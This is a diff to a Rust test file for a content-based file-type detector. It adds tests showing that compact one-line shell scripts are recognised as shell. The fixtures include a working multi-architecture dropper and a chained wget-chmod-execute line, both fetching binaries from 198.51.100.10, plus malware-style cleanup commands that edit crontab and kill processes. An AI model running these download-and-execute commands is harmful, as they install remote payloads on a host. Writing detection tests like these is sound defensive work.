@@ -111,6 +111,21 @@ fn shell_heuristic() {
 }
 
 #[test]
+fn compact_single_line_posix_shell_is_shell() {
+    let dropper = b"a=Xb878;b=42e5;echo $a$b;A=$(uname -m);B=;case $A in x86_64|amd64)A=x86_64;;mips*)A=mips;B=mipsel;;esac;for X in $A $B;do rm -f /dev/.sp;wget -qO /dev/.sp http://198.51.100.10:48180/bin.$X||curl -fsSL -o /dev/.sp http://198.51.100.10:48180/bin.$X||busybox wget -qO /dev/.sp http://198.51.100.10:48180/bin.$X;[ -s /dev/.sp ]&&{ chmod 755 /dev/.sp;/dev/.sp;};done";
+    assert_eq!(detect_from_content(dropper), Some(FileType::Shell));
+
+    let chained = b"wget -qO /tmp/.p http://198.51.100.10/p;chmod 755 /tmp/.p&&/tmp/.p";
+    assert_eq!(detect_from_content(chained), Some(FileType::Shell));
+
+    // Minified JS identifiers and C labels must not trigger shell terminators.
+    let js = b"try{a=1;filter(x)}finally{b=2;done:break}";
+    assert_ne!(detect_from_content(js), Some(FileType::Shell));
+    let c_label = b"int f(int x){ if(!x) goto done; return 1; done: return 0; }\n";
+    assert_ne!(detect_from_content(c_label), Some(FileType::Shell));
+}
+
+#[test]
 fn shebangless_command_list_is_shell() {
     let data = b"rm -rf /etc/init.d/DbSecuritySpt\nrm -rf /usr/bin/.sshd\n\
 chattr -ia /etc/crontab\nsed -i '$d' /etc/crontab\npkill -f /tmp/linux\n";
